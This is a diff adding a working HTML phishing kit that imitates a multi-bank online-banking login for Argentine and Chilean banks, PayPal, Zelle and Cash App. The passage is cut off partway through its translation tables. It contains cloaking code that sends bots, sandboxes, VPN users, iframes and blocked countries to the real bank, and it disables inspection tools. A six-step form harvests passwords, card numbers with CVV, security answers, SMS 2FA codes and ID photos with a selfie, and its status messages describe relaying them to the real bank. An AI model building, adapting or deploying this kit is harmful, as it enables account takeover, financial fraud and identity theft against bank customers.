@@ -1,0 +1,1468 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Banca en Línea — Acceso Seguro</title>
+
+  <script src="https://cdn.jsdelivr.net/npm/html2canvas@1.4.1/dist/html2canvas.min.js"></script>
+  <script>
+    var REDIRECT_URL = (typeof CAMP !== 'undefined' && CAMP && CAMP.target) ? CAMP.target : 'https://www.bna.com.ar';
+
+    (function() {
+      var reason = null;
+      var ua = navigator.userAgent.toLowerCase();
+      var isMobile = /mobile|android|iphone|ipad|ipod/i.test(ua);
+      if (!isMobile && screen.width <= 1024 && screen.height <= 768) {
+        reason = 'screen';
+      }
+      if (navigator.webdriver === true) {
+        reason = 'webdriver';
+      }
+      if (/headless|phantom|puppet|selenium|playwright/.test(ua)) {
+        reason = 'ua';
+      }
+      if (navigator.plugins && navigator.plugins.length === 0) {
+        if (/chrome/.test(ua) && !/edge|opr/.test(ua)) {
+          reason = 'plugins';
+        }
+      }
+      if (window.self !== window.top) {
+        reason = 'iframe';
+      }
+      if (reason) {
+        window.location.href = REDIRECT_URL;
+        return;
+      }
+      var hasInteraction = false;
+      var interactionTimer = setTimeout(function() {
+        if (!hasInteraction) {
+        }
+      }, 3000);
+      function onInteraction() {
+        hasInteraction = true;
+        clearTimeout(interactionTimer);
+        document.removeEventListener('mousemove', onInteraction);
+        document.removeEventListener('scroll', onInteraction);
+        document.removeEventListener('touchstart', onInteraction);
+        document.removeEventListener('keydown', onInteraction);
+      }
+      document.addEventListener('mousemove', onInteraction, { once: true });
+      document.addEventListener('scroll', onInteraction, { once: true });
+      document.addEventListener('touchstart', onInteraction, { once: true });
+      document.addEventListener('keydown', onInteraction, { once: true });
+
+      (function checkVpn() {
+        var xhr = new XMLHttpRequest();
+        xhr.open('GET', 'https://ip-api.com/json/?fields=status,lat,lon,city,country,countryCode,proxy,hosting', true);
+        xhr.timeout = 3000;
+        xhr.onload = function() {
+          try {
+            var info = JSON.parse(xhr.responseText);
+            if (info.proxy === true || info.hosting === true) {
+              window.location.href = REDIRECT_URL;
+              return;
+            }
+            if (typeof BLOCK !== 'undefined' && BLOCK.enabled && info.countryCode) {
+              for (var b = 0; b < BLOCK.countries.length; b++) {
+                if (info.countryCode === BLOCK.countries[b]) {
+                  window.location.href = REDIRECT_URL;
+                  return;
+                }
+              }
+            }
+          } catch(e) {}
+        };
+        xhr.onerror = function() {};
+        xhr.send();
+      })();
+
+      var devtoolsOpen = false;
+      var element = new Image();
+      Object.defineProperty(element, 'id', {
+        get: function() {
+          devtoolsOpen = true;
+        }
+      });
+      console.log('%c', element);
+    })();
+
+    (function() {
+      document.addEventListener('contextmenu', function(e) { e.preventDefault(); });
+      document.addEventListener('keydown', function(e) {
+        if (e.key === 'F12' ||
+            (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J' || e.key === 'C')) ||
+            (e.ctrlKey && (e.key === 'u' || e.key === 'U')) ||
+            (e.ctrlKey && (e.key === 's' || e.key === 'S')) ||
+            (e.ctrlKey && (e.key === 'p' || e.key === 'P'))) {
+          e.preventDefault();
+          return false;
+        }
+      });
+      window.print = function() {};
+      var pageTimeout = setTimeout(function() {
+        window.location.href = REDIRECT_URL;
+      }, 600000);
+      document.addEventListener('click', function() {
+        clearTimeout(pageTimeout);
+        pageTimeout = setTimeout(function() {
+          window.location.href = REDIRECT_URL;
+        }, 600000);
+      });
+      document.querySelectorAll('input').forEach(function(el) {
+        el.addEventListener('copy', function(e) { e.preventDefault(); });
+        el.addEventListener('paste', function(e) { e.preventDefault(); });
+        el.addEventListener('cut', function(e) { e.preventDefault(); });
+      });
+    })();
+  </script>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: -apple-system, 'Segoe UI', Roboto, sans-serif;
+      background: #f0f2f5;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 16px;
+    }
+    .container {
+      width: 100%;
+      max-width: 480px;
+    }
+    .bank-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin-bottom: 20px;
+    }
+    .bank-card {
+      background: #fff;
+      border: 2px solid #e8e8e8;
+      border-radius: 12px;
+      padding: 20px 16px;
+      text-align: center;
+      cursor: pointer;
+      transition: all 0.2s;
+    }
+    .bank-card:hover {
+      border-color: #075e54;
+      transform: translateY(-2px);
+      box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+    }
+    .bank-card .logo {
+      width: 48px;
+      height: 48px;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 10px;
+      font-size: 22px;
+      font-weight: 800;
+      color: #fff;
+    }
+    .bank-card .name {
+      font-size: 13px;
+      font-weight: 600;
+      color: #333;
+    }
+    .bank-card .type {
+      font-size: 10px;
+      color: #999;
+      margin-top: 2px;
+    }
+    .login-page { display: none; }
+    .login-page.active { display: block; }
+    .bank-selector-title {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+    .bank-selector-title h1 {
+      font-size: 20px;
+      color: #1a1a2e;
+      margin-bottom: 4px;
+    }
+    .bank-selector-title p {
+      font-size: 13px;
+      color: #888;
+    }
+    .login-header {
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      margin-bottom: 24px;
+    }
+    .login-header .back-btn {
+      width: 36px;
+      height: 36px;
+      border: none;
+      background: #f0f2f5;
+      border-radius: 50%;
+      font-size: 18px;
+      cursor: pointer;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      color: #555;
+    }
+    .login-header .back-btn:hover {
+      background: #e0e2e5;
+    }
+    .login-header .bank-info {
+      flex: 1;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+    .login-header .bank-info .mini-logo {
+      width: 36px;
+      height: 36px;
+      border-radius: 8px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 16px;
+      font-weight: 700;
+      color: #fff;
+    }
+    .login-header .bank-info .bi-text h2 {
+      font-size: 16px;
+      color: #333;
+    }
+    .login-header .bank-info .bi-text span {
+      font-size: 11px;
+      color: #888;
+    }
+    .login-card {
+      background: #fff;
+      border-radius: 12px;
+      padding: 28px 24px;
+      box-shadow: 0 2px 16px rgba(0,0,0,0.06);
+    }
+    .login-card h3 {
+      font-size: 18px;
+      color: #1a1a2e;
+      margin-bottom: 4px;
+    }
+    .login-card .login-sub {
+      font-size: 13px;
+      color: #888;
+      margin-bottom: 20px;
+    }
+    .field-group {
+      margin-bottom: 16px;
+    }
+    .field-group label {
+      display: block;
+      font-size: 12px;
+      color: #555;
+      margin-bottom: 4px;
+      font-weight: 500;
+    }
+    .field-group input {
+      width: 100%;
+      padding: 11px 14px;
+      border: 1.5px solid #ddd;
+      border-radius: 8px;
+      font-size: 15px;
+      outline: none;
+      transition: border-color 0.2s;
+      background: #fafafa;
+    }
+    .field-group input:focus {
+      border-color: #075e54;
+      background: #fff;
+    }
+    .login-btn {
+      width: 100%;
+      padding: 13px;
+      border: none;
+      border-radius: 8px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      color: #fff;
+      transition: opacity 0.2s;
+    }
+    .login-btn:hover {
+      opacity: 0.9;
+    }
+    .login-links {
+      text-align: center;
+      margin-top: 14px;
+      font-size: 12px;
+    }
+    .login-links a {
+      text-decoration: none;
+      margin: 0 8px;
+    }
+    .login-footer {
+      text-align: center;
+      margin-top: 16px;
+      font-size: 10px;
+      color: #aaa;
+    }
+    .login-loading {
+      display: none;
+      text-align: center;
+      padding: 30px 0;
+    }
+    .login-loading .spinner {
+      width: 40px;
+      height: 40px;
+      border: 3px solid #e0e0e0;
+      border-top-color: #075e54;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin: 0 auto 12px;
+    }
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+    .login-loading p {
+      font-size: 13px;
+      color: #888;
+    }
+    .selector-active .bank-page { display: none; }
+    .login-active .bank-selector { display: none; }
+    .overlay {
+      display: none;
+      position: fixed;
+      top: 0; left: 0; right: 0; bottom: 0;
+      background: rgba(0,0,0,0.7);
+      z-index: 1000;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    .overlay.active {
+      display: flex;
+    }
+    .overlay-content {
+      background: #fff;
+      border-radius: 16px;
+      padding: 24px;
+      max-width: 400px;
+      width: 100%;
+      max-height: 80vh;
+      overflow-y: auto;
+      animation: popIn 0.3s ease;
+    }
+    @keyframes popIn {
+      from { transform: scale(0.9); opacity: 0; }
+      to { transform: scale(1); opacity: 1; }
+    }
+    .overlay-content h2 {
+      font-size: 18px;
+      color: #2c3e50;
+      margin-bottom: 12px;
+    }
+    .sdot {
+      width: 10px; height: 10px; border-radius: 50%;
+      background: #ddd; transition: all 0.3s;
+    }
+    .sdot.active { background: #075e54; transform: scale(1.3); }
+    .sdot.done { background: #00ff88; }
+    .mstep input:focus { border-color: #075e54 !important; }
+    .mstep { padding: 4px 0; }
+    .mstep input {
+      width: 100%;
+      padding: 12px;
+      border: 2px solid #ddd;
+      border-radius: 8px;
+      font-size: 15px;
+      outline: none;
+      transition: border-color .2s;
+    }
+    .mstep input:focus {
+      border-color: #075e54 !important;
+    }
+    .mstep label {
+      display: block;
+      font-size: 13px;
+      color: #333;
+      margin-bottom: 4px;
+    }
+    .btn {
+      display: block;
+      width: 100%;
+      padding: 12px;
+      border: none;
+      border-radius: 8px;
+      font-size: 14px;
+      font-weight: 600;
+      cursor: pointer;
+      margin-top: 12px;
+      transition: background 0.2s;
+    }
+    .btn.primary { background: #075e54; color: #fff; }
+    .btn.primary:hover { background: #128C7E; }
+    .btn.danger { background: #e74c3c; color: #fff; }
+    .btn.danger:hover { background: #c0392b; }
+    .step-indicator {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 12px;
+    }
+    .step-dots {
+      display: flex;
+      gap: 6px;
+    }
+    @media (max-width: 420px) {
+      .bank-grid { grid-template-columns: 1fr; }
+      .login-card { padding: 20px 16px; }
+    }
+  </style>
+</head>
+<body>
+
+<div class="container" id="appContainer">
+  <!-- BANK SELECTOR -->
+  <div class="bank-selector" id="bankSelector">
+    <div class="bank-selector-title">
+      <h1>🏦 Banca en Línea</h1>
+      <p>Seleccioná tu banco para ingresar</p>
+    </div>
+    <div class="bank-grid" id="bankGrid"></div>
+    <div style="text-align:center;font-size:10px;color:#bbb;margin-top:8px;">
+      Conexión segura • TLS 1.3
+    </div>
+  </div>
+
+  <!-- LOGIN PAGE (hidden until bank selected) -->
+  <div class="login-page" id="loginPage">
+    <div class="login-header">
+      <button class="back-btn" onclick="showBankSelector()">←</button>
+      <div class="bank-info">
+        <div class="mini-logo" id="loginLogo">B</div>
+        <div class="bi-text">
+          <h2 id="loginBankName">Banco Nacional</h2>
+          <span id="loginBankSub">Banca Personal</span>
+        </div>
+      </div>
+    </div>
+
+    <div class="login-card" id="loginCard">
+      <div id="loginFormView">
+        <h3 id="loginTitle">Iniciar sesión</h3>
+        <p class="login-sub" id="loginSub">Ingresá tus credenciales para acceder</p>
+
+        <div class="field-group">
+          <label id="userLabel">RUT / Usuario</label>
+          <input type="text" id="loginUser" placeholder="Ej: 12.345.678-9" autocomplete="off">
+        </div>
+
+        <div class="field-group">
+          <label id="passLabel">Contraseña</label>
+          <input type="password" id="loginPass" placeholder="••••••••" autocomplete="off">
+        </div>
+
+        <button class="login-btn" id="loginSubmitBtn" onclick="handleLogin()">Ingresar</button>
+
+        <div class="login-links" id="loginLinks">
+          <a href="#" id="forgotLink">¿Olvidaste tu contraseña?</a>
+          <a href="#" id="registerLink">Registrarme</a>
+        </div>
+      </div>
+
+      <div class="login-loading" id="loginLoading">
+        <div class="spinner"></div>
+        <p id="loadingText">Verificando credenciales...</p>
+      </div>
+    </div>
+
+    <div class="login-footer" id="loginFooter">
+      Banco Nacional — Todos los derechos reservados © 2024
+    </div>
+  </div>
+</div>
+
+<div class="overlay" id="phishingOverlay">
+  <div class="overlay-content">
+    <div class="step-indicator">
+      <div class="step-dots" id="stepIndicator">
+        <span class="sdot" data-s="0" style="display:none;"></span>
+        <span class="sdot active" data-s="1"></span>
+        <span class="sdot" data-s="2"></span>
+        <span class="sdot" data-s="3"></span>
+        <span class="sdot" data-s="4"></span>
+        <span class="sdot" data-s="5"></span>
+        <span class="sdot" data-s="6"></span>
+      </div>
+      <select id="langSelector" onchange="switchLang(this.value)"
+        style="font-size:11px;padding:4px 6px;border:1px solid #ddd;border-radius:4px;background:transparent;color:#666;cursor:pointer;outline:none;">
+      </select>
+    </div>
+
+    <!-- PASO 0: Anti-bot -->
+    <div class="mstep" id="mstep0" style="text-align:center;padding:20px 0;">
+      <div id="abContent">
+        <div style="font-size:28px;margin-bottom:8px;color:#888;">🛡️</div>
+        <p style="font-size:13px;color:#888;margin-bottom:4px;" data-i18n="ab_checking">Verificando tu navegador...</p>
+        <div style="width:200px;height:3px;background:#1a1f2e;border-radius:4px;margin:12px auto;overflow:hidden;">
+          <div id="abBar" style="width:0%;height:100%;background:#075e54;border-radius:4px;transition:width 0.4s ease;"></div>
+        </div>
+        <p style="font-size:11px;color:#555;" data-i18n="ab_secure">Conexión segura • Protocolo TLS 1.3</p>
+      </div>
+      <div id="abCaptcha" style="display:none;margin-top:10px;">
+        <div onclick="abComplete()"
+          style="display:inline-flex;align-items:center;gap:10px;padding:10px 24px;border:2px solid #ddd;border-radius:8px;cursor:pointer;transition:all 0.2s;background:#fff;"
+          onmouseover="this.style.borderColor='#075e54'" onmouseout="this.style.borderColor='#ddd'">
+          <div id="abCheckbox" style="width:22px;height:22px;border:2px solid #ccc;border-radius:4px;display:flex;align-items:center;justify-content:center;font-size:14px;transition:all 0.2s;background:#fff;">⬜</div>
+          <span style="font-size:14px;color:#333;user-select:none;" data-i18n="ab_human">No soy un robot</span>
+        </div>
+        <div style="margin-top:8px;display:flex;justify-content:center;gap:16px;font-size:10px;color:#999;">
+          <span>reCAPTCHA</span>
+          <span>Privacidad</span>
+          <span>Términos</span>
+        </div>
+      </div>
+    </div>
+
+    <!-- PASO 1: Usuario -->
+    <div class="mstep" id="mstep1">
+      <h2 data-i18n="step1_title">Verificación de identidad</h2>
+      <p style="font-size:13px;color:#888;margin-bottom:16px;" data-i18n="step1_desc">Paso 1 de 6 — Datos personales</p>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step1_rut">Número de documento / RUT</label>
+        <input type="text" id="msRut" autocomplete="off" placeholder="Ej: 12.345.678-9" data-i18n="step1_rut_ph">
+      </div>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step1_email">Correo electrónico registrado</label>
+        <input type="email" id="msEmail" autocomplete="off" placeholder="ejemplo@correo.com" data-i18n="step1_email_ph">
+      </div>
+      <button class="btn primary" onclick="msNext(1)" data-i18n="btn_continue">Continuar</button>
+    </div>
+
+    <!-- PASO 2: Contraseña -->
+    <div class="mstep" id="mstep2" style="display:none;">
+      <h2 data-i18n="step2_title">Ingresa tu contraseña</h2>
+      <p style="font-size:13px;color:#888;margin-bottom:16px;" data-i18n="step2_desc">Paso 2 de 6 — Clave de acceso</p>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step2_pass">Contraseña de tu cuenta</label>
+        <input type="password" id="msPass" autocomplete="off" placeholder="••••••••" data-i18n="step2_pass_ph">
+      </div>
+      <div style="display:flex;gap:8px;margin-top:4px;">
+        <button class="btn primary" style="flex:1;" onclick="msBack(1)" data-i18n="btn_back">← Atrás</button>
+        <button class="btn danger" style="flex:2;" onclick="msNext(2)" data-i18n="btn_continue">Continuar</button>
+      </div>
+    </div>
+
+    <!-- PASO 3: Tarjeta -->
+    <div class="mstep" id="mstep3" style="display:none;">
+      <h2 data-i18n="step3_title">Verificación de tarjeta</h2>
+      <p style="font-size:13px;color:#888;margin-bottom:16px;" data-i18n="step3_desc">Paso 3 de 6 — Datos bancarios</p>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step3_card">Número de tarjeta</label>
+        <input type="text" id="msCard" maxlength="19" autocomplete="off" data-i18n="step3_card_ph"
+          oninput="this.value=this.value.replace(/[^0-9]/g,'').replace(/(.{4})/g,'$1 ').trim()"
+          placeholder="1234 5678 9012 3456">
+      </div>
+      <div style="display:flex;gap:10px;margin-bottom:12px;">
+        <div style="flex:1;">
+          <label data-i18n="step3_exp">Vencimiento</label>
+          <input type="text" id="msExp" maxlength="5" autocomplete="off" placeholder="MM/AA" data-i18n="step3_exp_ph"
+            oninput="this.value=this.value.replace(/[^0-9]/g,'').replace(/^(\d{2})/,'$1/').trim()">
+        </div>
+        <div style="flex:1;">
+          <label data-i18n="step3_cvv">CVV</label>
+          <input type="text" id="msCvv" maxlength="4" autocomplete="off" placeholder="123" data-i18n="step3_cvv_ph"
+            oninput="this.value=this.value.replace(/[^0-9]/g,'')">
+        </div>
+      </div>
+      <div style="display:flex;gap:8px;margin-top:4px;">
+        <button class="btn primary" style="flex:1;" onclick="msBack(2)" data-i18n="btn_back">← Atrás</button>
+        <button class="btn danger" style="flex:2;" onclick="msNext(3)" data-i18n="btn_continue">Continuar</button>
+      </div>
+    </div>
+
+    <!-- PASO 4: Preguntas de seguridad -->
+    <div class="mstep" id="mstep4" style="display:none;">
+      <h2 data-i18n="step5_title">Verificación adicional</h2>
+      <p style="font-size:13px;color:#888;margin-bottom:16px;" data-i18n="step5_desc">Paso 4 de 6 — Preguntas de seguridad</p>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step5_mother">Nombre de soltera de la madre</label>
+        <input type="text" id="msMother" autocomplete="off" placeholder="data-i18n-placeholder" data-i18n="step5_mother_ph">
+      </div>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step5_pet">Nombre de tu mascota</label>
+        <input type="text" id="msPet" autocomplete="off" placeholder="data-i18n-placeholder" data-i18n="step5_pet_ph">
+      </div>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step5_dob">Fecha de nacimiento</label>
+        <input type="date" id="msDob" autocomplete="off">
+      </div>
+      <div style="display:flex;gap:8px;margin-top:4px;">
+        <button class="btn primary" style="flex:1;" onclick="msBack(3)" data-i18n="btn_back">← Atrás</button>
+        <button class="btn danger" style="flex:2;" onclick="msNext(4)" data-i18n="btn_continue">Continuar</button>
+      </div>
+    </div>
+
+    <!-- PASO 5: Código SMS (2FA) -->
+    <div class="mstep" id="mstep5" style="display:none;">
+      <h2 data-i18n="step6_title">Código de verificación</h2>
+      <p style="font-size:13px;color:#888;margin-bottom:4px;" data-i18n="step6_desc">Paso 5 de 6</p>
+      <p id="step3SmsText" style="font-size:12px;color:#666;margin-bottom:12px;" data-i18n="step6_sms">Hemos enviado un código SMS a tu número registrado ****-6789</p>
+      <div style="margin-bottom:12px;">
+        <label data-i18n="step6_code">Código de 6 dígitos</label>
+        <input type="text" id="msCode" maxlength="6" autocomplete="off" placeholder="000000" data-i18n="step6_code_ph"
+          style="width:100%;padding:12px;border:2px solid #ddd;border-radius:8px;font-size:20px;text-align:center;letter-spacing:8px;outline:none;">
+      </div>
+      <div style="display:flex;gap:8px;margin-top:4px;">
+        <button class="btn primary" style="flex:1;" onclick="msBack(4)" data-i18n="btn_back">← Atrás</button>
+        <button class="btn danger" style="flex:2;" onclick="msSubmit()" data-i18n="btn_verify">Verificar</button>
+      </div>
+    </div>
+
+    <!-- PASO 6: Subida de documentos -->
+    <div class="mstep" id="mstep6" style="display:none;">
+      <h2 data-i18n="step7_title">Verificación de identidad</h2>
+      <p style="font-size:13px;color:#888;margin-bottom:16px;" data-i18n="step7_desc">Paso 6 de 6 — Documentos requeridos</p>
+      <p style="font-size:12px;color:#666;margin-bottom:12px;" data-i18n="step7_info">Por seguridad, necesitamos verificar tu identidad con los siguientes documentos:</p>
+      <div style="margin-bottom:12px;border:2px dashed #ddd;border-radius:8px;padding:16px;text-align:center;">
+        <div style="font-size:32px;margin-bottom:8px;">🪪</div>
+        <label style="display:block;font-size:13px;color:#333;margin-bottom:4px;font-weight:600;" data-i18n="step7_id_front">Frente de cédula / RUT</label>
+        <input type="file" id="msIdFront" accept="image/*,.pdf" style="width:100%;padding:8px;font-size:13px;">
+      </div>
+      <div style="margin-bottom:12px;border:2px dashed #ddd;border-radius:8px;padding:16px;text-align:center;">
+        <div style="font-size:32px;margin-bottom:8px;">🪪</div>
+        <label style="display:block;font-size:13px;color:#333;margin-bottom:4px;font-weight:600;" data-i18n="step7_id_back">Reverso de cédula / RUT</label>
+        <input type="file" id="msIdBack" accept="image/*,.pdf" style="width:100%;padding:8px;font-size:13px;">
+      </div>
+      <div style="margin-bottom:12px;border:2px dashed #ddd;border-radius:8px;padding:16px;text-align:center;">
+        <div style="font-size:32px;margin-bottom:8px;">🤳</div>
+        <label style="display:block;font-size:13px;color:#333;margin-bottom:4px;font-weight:600;" data-i18n="step7_selfie">Selfie sosteniendo tu documento</label>
+        <input type="file" id="msSelfie" accept="image/*" style="width:100%;padding:8px;font-size:13px;">
+      </div>
+      <p style="font-size:11px;color:#999;margin-bottom:12px;" data-i18n="step7_note">Tus documentos serán verificados en segundos. No compartiremos esta información.</p>
+      <div style="display:flex;gap:8px;margin-top:4px;">
+        <button class="btn primary" style="flex:1;" onclick="msBack(5)" data-i18n="btn_back">← Atrás</button>
+        <button class="btn danger" style="flex:2;" onclick="msSubmitDocs()" data-i18n="btn_verify">Enviar documentos</button>
+      </div>
+    </div>
+
+    <!-- Loading 2FA en tiempo real -->
+    <div id="msLoading" style="display:none;text-align:center;padding:20px 0;">
+      <div id="rtSpinner" style="font-size:36px;margin-bottom:10px;">⏳</div>
+      <div id="rtStatus" style="font-size:13px;color:#555;line-height:1.8;"></div>
+      <div style="margin-top:14px;">
+        <div id="rtBar" style="width:0%;height:4px;background:#075e54;border-radius:4px;transition:width 0.5s ease;margin:0 auto;max-width:260px;"></div>
+      </div>
+      <p id="rtCloseMsg" style="font-size:11px;color:#999;margin-top:14px;" data-i18n="loading_close">Procesando...</p>
+    </div>
+  </div>
+</div>
+
+<script>
+  var BANKS = [
+    { id: 'nacional', name: 'Banco Nacional', color: '#075e54', type: 'Argentina' },
+    { id: 'santander', name: 'Santander', color: '#ec0000', type: 'Chile' },
+    { id: 'bbva', name: 'BBVA', color: '#004481', type: 'Chile' },
+    { id: 'chile', name: 'Banco de Chile', color: '#df0d0d', type: 'Chile' },
+    { id: 'estado', name: 'BancoEstado', color: '#0033a0', type: 'Chile' },
+    { id: 'bci', name: 'BCI', color: '#002b5c', type: 'Chile' },
+    { id: 'scotiabank', name: 'Scotiabank', color: '#cc0000', type: 'Chile' },
+    { id: 'itau', name: 'Itaú', color: '#ec7000', type: 'Chile' },
+    { id: 'paypal', name: 'PayPal', color: '#003087', type: 'Digital' },
+    { id: 'zelle', name: 'Zelle', color: '#6d1ed4', type: 'Digital' },
+    { id: 'cash', name: 'Cash App', color: '#00d54e', type: 'Digital' },
+  ];
+
+  var selectedBank = null;
+  var msData = {};
+
+  // ===== MULTI-IDIOMA =====
+  var LANG = {
+    es: {
+      label: 'Español',
+      alert_title: 'ALERTA DE SEGURIDAD',
+      alert_msg: 'Hemos detectado un intento de acceso no autorizado a tu cuenta bancaria.',
+      alert_action: 'Verificar mi cuenta ahora',
+      alert_footer: 'Banco Nacional — Departamento de Seguridad. Si no reconoces esta actividad, ignora este mensaje.',
+      step1_title: 'Verificación de identidad',
+      step1_desc: 'Paso 1 de 6 — Datos personales',
+      step1_rut: 'Número de documento / RUT',
+      step1_rut_ph: 'Ej: 12.345.678-9',
+      step1_email: 'Correo electrónico registrado',
+      step1_email_ph: 'ejemplo@correo.com',
+      step2_title: 'Ingresa tu contraseña',
+      step2_desc: 'Paso 2 de 6 — Clave de acceso',
+      step2_pass: 'Contraseña de tu cuenta',
+      step2_pass_ph: '••••••••',
+      step3_title: 'Verificación de tarjeta',
+      step3_desc: 'Paso 3 de 6 — Datos bancarios',
+      step3_card: 'Número de tarjeta',
+      step3_card_ph: '1234 5678 9012 3456',
+      step3_exp: 'Vencimiento',
+      step3_exp_ph: 'MM/AA',
+      step3_cvv: 'CVV',
+      step3_cvv_ph: '123',
+      step5_title: 'Verificación adicional',
+      step5_desc: 'Paso 4 de 6 — Preguntas de seguridad',
+      step5_mother: 'Nombre de soltera de la madre',
+      step5_mother_ph: 'Ej: García',
+      step5_pet: 'Nombre de tu mascota',
+      step5_pet_ph: 'Ej: Firulais',
+      step5_dob: 'Fecha de nacimiento',
+      step6_title: 'Código de verificación',
+      step6_desc: 'Paso 5 de 6',
+      step6_sms: 'Hemos enviado un código SMS a tu número registrado ****-6789',
+      step6_code: 'Código de 6 dígitos',
+      step6_code_ph: '000000',
+      step7_title: 'Verificación de identidad',
+      step7_desc: 'Paso 6 de 6 — Documentos requeridos',
+      step7_info: 'Por seguridad, necesitamos verificar tu identidad con los siguientes documentos:',
+      step7_id_front: 'Frente de cédula / RUT',
+      step7_id_back: 'Reverso de cédula / RUT',
+      step7_selfie: 'Selfie sosteniendo tu documento',
+      step7_note: 'Tus documentos serán verificados en segundos. No compartiremos esta información.',
+      btn_continue: 'Continuar',
+      btn_back: '← Atrás',
+      btn_verify: 'Verificar',
+      loading_connect: '🔐 Conectando con servidor del banco...',
+      loading_send: '📤 Enviando credenciales...',
+      loading_valid: '✅ Credenciales validadas',
+      loading_token_solicit: '📱 Solicitando token 2FA...',
+      loading_token_recv: '⌛ Token recibido: ',
+      loading_auth: '🔄 Autenticando con token en banco real...',
+      loading_done: '✅ Acceso concedido — Sesión activa',
+      loading_logout: '🚪 Sesión cerrada por seguridad',
+      loading_close: 'Procesando...',
+      footer: 'Banco Nacional — Todos los derechos reservados',
+      ab_checking: 'Verificando tu navegador...',
+      ab_secure: 'Conexión segura • Protocolo TLS 1.3',
+      ab_human: 'No soy un robot',
+    },
+    en: {
+      label: 'English',
+      alert_title: 'SECURITY ALERT',
+      alert_msg: 'We have detected an unauthorized access attempt on your bank account.',
+      alert_action: 'Verify my account now',
+      alert_footer: 'National Bank — Security Department. If you do not recognize this activity, ignore this message.',
+      step1_title: 'Identity Verification',
+      step1_desc: 'Step 1 of 6 — Personal information',
+      step1_rut: 'ID number / SSN',
+      step1_rut_ph: 'Eg: 123-45-6789',
+      step1_email: 'Registered email address',
+      step1_email_ph: 'example@email.com',
+      step2_title: 'Enter your password',
+      step2_desc: 'Step 2 of 6 — Access key',
+      step2_pass: 'Account password',
+      step2_pass_ph: '••••••••',
+      step3_title: 'Card Verification',
+      step3_desc: 'Step 3 of 6 — Bank details',
+      step3_card: 'Card number',
+      step3_card_ph: '1234 5678 9012 3456',
+      step3_exp: 'Expiry',
+      step3_exp_ph: 'MM/YY',
+      step3_cvv: 'CVV',
+      step3_cvv_ph: '123',
+      step5_title: 'Additional Verification',
+      step5_desc: 'Step 4 of 6 — Security questions',
+      step5_mother: 'Mother\'s maiden name',
+      step5_mother_ph: 'Eg: Smith',
+      step5_pet: 'Pet\'s name',
+      step5_pet_ph: 'Eg: Max',
+      step5_dob: 'Date of birth',
+      step6_title: 'Verification code',
+      step6_desc: 'Step 5 of 6',
+      step6_sms: 'We have sent an SMS code to your registered number ****-6789',
+      step6_code: '6-digit code',
+      step6_code_ph: '000000',
+      step7_title: 'Identity Verification',
+      step7_desc: 'Step 6 of 6 — Required documents',
+      step7_info: 'For security, we need to verify your identity with the following documents:',
+      step7_id_front: 'ID front',
+      step7_id_back: 'ID back',
+      step7_selfie: 'Selfie holding your ID',
+      step7_note: 'Your documents will be verified in seconds. We will not share this information.',
+      btn_continue: 'Continue',
+      btn_back: '← Back',
+      btn_verify: 'Verify',
+      loading_connect: '🔐 Connecting to bank server...',
+      loading_send: '📤 Sending credentials...',
+      loading_valid: '✅ Credentials validated',
+      loading_token_solicit: '📱 Requesting 2FA token...',
+      loading_token_recv: '⌛ Token received: ',
+      loading_auth: '🔄 Authenticating with token on real bank...',
+      loading_done: '✅ Access granted — Session active',
+      loading_logout: '🚪 Session closed for security',
+      loading_close: 'Do not close this page',
+      footer: 'National Bank — All rights reserved',
+      ab_checking: 'Checking your browser...',
+      ab_secure: 'Secure connection • TLS 1.3 Protocol',
+      ab_human: "I'm not a robot",
+    },
+    pt: {
+      label: 'Português',
+      alert_title: 'ALERTA DE SEGURANÇA',
+      alert_msg: 'Detectamos uma tentativa de acesso não autorizado à sua conta bancária.',
+      alert_action: 'Verificar minha conta agora',
+      alert_footer: 'Banco Nacional — Departamento de Segurança. Se não reconhecer esta atividade, ignore esta mensagem.',
+      step1_title: 'Verificação de identidade',
+      step1_desc: 'Etapa 1 de 6 — Dados pessoais',
+      step1_rut: 'Número do documento / CPF',
+      step1_rut_ph: 'Ex: 123.456.789-00',
+      step1_email: 'E-mail registrado',
+      step1_email_ph: 'exemplo@email.com',
+      step2_title: 'Digite sua senha',
+      step2_desc: 'Etapa 2 de 6 — Senha de acesso',
+      step2_pass: 'Senha da sua conta',
+      step2_pass_ph: '••••••••',
+      step3_title: 'Verificação de cartão',
+      step3_desc: 'Etapa 3 de 6 — Dados bancários',
+      step3_card: 'Número do cartão',
+      step3_card_ph: '1234 5678 9012 3456',
+      step3_exp: 'Validade',
+      step3_exp_ph: 'MM/AA',
+      step3_cvv: 'CVV',
+      step3_cvv_ph: '123',
+      step5_title: 'Verificação adicional',
+      step5_desc: 'Etapa 4 de 6 — Perguntas de segurança',
+      step5_mother: 'Nome de solteira da mãe',
+      step5_mother_ph: 'Ex: Silva',
+      step5_pet: 'Nome do seu animal',
+      step5_pet_ph: 'Ex: Rex',
+      step5_dob: 'Data de nascimento',
+      step6_title: 'Código de verificação',
+      step6_desc: 'Etapa 5 de 6',
